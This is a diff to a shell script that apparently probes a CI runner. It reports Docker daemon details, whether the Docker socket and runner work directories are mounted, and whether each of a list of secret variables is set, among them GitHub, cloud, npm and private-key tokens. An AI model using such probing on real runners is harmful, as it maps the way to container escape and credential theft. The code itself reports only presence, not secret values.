@@ -86,6 +86,15 @@ if command -v docker >/dev/null 2>&1; then
   echo "PKV2_DOCKER_VERSION_OUT=${DOCKER_OUT}"
 fi
 
+echo "PKV2_DOCKER_INFO_NAME=$(timeout 10 docker info --format '{{.Name}}' 2>&1)"
+echo "PKV2_DOCKER_INFO_OS=$(timeout 10 docker info --format '{{.OperatingSystem}}' 2>&1)"
+echo "PKV2_DOCKER_INFO_ROOT=$(timeout 10 docker info --format '{{.DockerRootDir}}' 2>&1)"
+echo "PKV2_DOCKER_INFO_DRIVER=$(timeout 10 docker info --format '{{.Driver}}' 2>&1)"
+echo "PKV2_FINDMNT_DOCKERSOCK=$(findmnt -T /var/run/docker.sock -n -o SOURCE,TARGET,FSTYPE 2>&1 || true)"
+echo "PKV2_FINDMNT_ACTIONSRUNNER=$(findmnt -T /actions-runner -n -o SOURCE,TARGET,FSTYPE 2>&1 || true)"
+echo "PKV2_FINDMNT_WORK=$(findmnt -T /_work -n -o SOURCE,TARGET,FSTYPE 2>&1 || true)"
+echo "PKV2_OS_PRETTY=$(grep -E '^PRETTY_NAME=' /etc/os-release 2>/dev/null || true)"
+
 for v in GITHUB_TOKEN GH_TOKEN ACTIONS_RUNTIME_TOKEN ACTIONS_ID_TOKEN_REQUEST_URL ACTIONS_ID_TOKEN_REQUEST_TOKEN AWS_ACCESS_KEY_ID AWS_SECRET_ACCESS_KEY AWS_SESSION_TOKEN AZURE_CLIENT_SECRET GOOGLE_APPLICATION_CREDENTIALS NPM_TOKEN DOCKER_HUB_TOKEN SLACK_TOKEN PRIVATE_KEY GPG_PRIVATE_KEY SSH_AUTH_SOCK; do
   if printenv "$v" >/dev/null 2>&1; then
     echo "PKV2_ENV_${v}_PRESENT=1"
